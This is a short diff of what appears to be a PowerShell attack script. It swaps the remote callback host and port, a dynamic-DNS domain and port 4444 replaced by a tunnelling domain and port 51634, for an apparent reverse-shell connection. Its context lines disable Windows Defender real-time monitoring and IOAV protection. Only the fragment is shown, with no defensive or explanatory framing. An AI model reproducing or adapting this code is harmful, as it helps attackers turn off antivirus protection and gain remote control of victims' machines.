@@ -1,5 +1,5 @@
-$ngrokHost = [System.Net.Dns]::GetHostAddresses("eztagurpidi.mooo.com")[0].IPAddressToString
-[int]$ngrokPort = 4444
+$ngrokHost = [System.Net.Dns]::GetHostAddresses("serveousercontent.com")[0].IPAddressToString
+[int]$ngrokPort = 51634
 
 Set-MpPreference -DisableRealtimeMonitoring $true `
                  -DisableIOAVProtection     $true `
